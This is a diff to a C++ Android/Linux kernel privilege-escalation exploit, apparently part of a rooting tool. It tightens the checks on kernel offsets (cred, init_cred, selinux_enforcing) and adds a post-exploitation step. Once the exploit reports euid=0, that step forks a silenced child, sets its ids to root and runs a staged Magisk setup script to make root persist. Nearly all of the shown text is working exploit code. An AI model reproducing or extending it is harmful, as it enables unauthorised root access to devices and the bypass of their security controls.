@@ -17,6 +17,7 @@
 #include "session/exploit_session.hpp"
 #include "support/logging.h"
 
+#include <fcntl.h>
 #include <linux/futex.h>
 #include <linux/perf_event.h>
 
@@ -386,11 +387,17 @@ namespace lsprivilege::session::backend {
         }
     } // namespace
 
+    bool legacy419_profile_supported(const profile::kernel_offsets &decoded) noexcept {
+        return decoded.uname_r && std::strcmp(decoded.uname_r, kRelease) == 0 &&
+               decoded.meta.kernel_major == 4 &&
+               decoded.route == profile::kRouteMulticastWaiter &&
+               decoded.task.cred != 0 && decoded.offsets.init_cred != 0 &&
+               decoded.offsets.selinux_enforcing != 0;
+    }
+
     StageResult run_legacy_419(ExploitSession &session, const profile::kernel_offsets &decoded,
                                const char *, bool) {
-        if (!decoded.uname_r || std::strcmp(decoded.uname_r, kRelease) != 0 ||
-            decoded.meta.kernel_major != 4 ||
-            decoded.route != profile::kRouteMulticastWaiter) {
+        if (!legacy419_profile_supported(decoded)) {
             pr_error("legacy419: unsupported profile (requires %s / kernel_major 4 / multicast_waiter)\n", kRelease);
             return StageResult::Failed;
         }
@@ -427,6 +434,34 @@ namespace lsprivilege::session::backend {
         if (!ok) { pr_error("legacy419: r2 failed\n"); close(s.sock); return StageResult::Failed; }
         pr_success("legacy419: r2-verified (euid=0)\n");
         close(s.sock);
+        /* Userspace Magisk handoff: CONFIG_MODULE_SIG_FORCE=y blocks unsigned
+         * .ko late-load, so the temporary root manager is started by the
+         * device's Magisk setup helper if it has been staged. */
+        const char *magisk_setup = "/data/local/tmp/setup_magisk_devon.sh";
+        if (access(magisk_setup, R_OK) == 0) {
+            const pid_t pid = fork();
+            if (pid == 0) {
+                setsid();
+                (void) setresgid(0, 0, 0);
+                (void) setresuid(0, 0, 0);
+                const int devnull = open("/dev/null", O_RDWR);
+                if (devnull >= 0) {
+                    (void) dup2(devnull, 0);
+                    (void) dup2(devnull, 1);
+                    (void) dup2(devnull, 2);
+                    if (devnull > 2) close(devnull);
+                }
+                execl("/system/bin/sh", "sh", magisk_setup, static_cast<char *>(nullptr));
+                _exit(127);
+            }
+            if (pid > 0) {
+                pr_success("legacy419: Magisk userspace handoff started pid=%d\n", static_cast<int>(pid));
+            } else {
+                pr_warning("legacy419: Magisk handoff fork failed errno=%d\n", errno);
+            }
+        } else {
+            pr_warning("legacy419: %s not staged; temporary root only\n", magisk_setup);
+        }
         return StageResult::Done;
     }
 } // namespace lsprivilege::session::backend
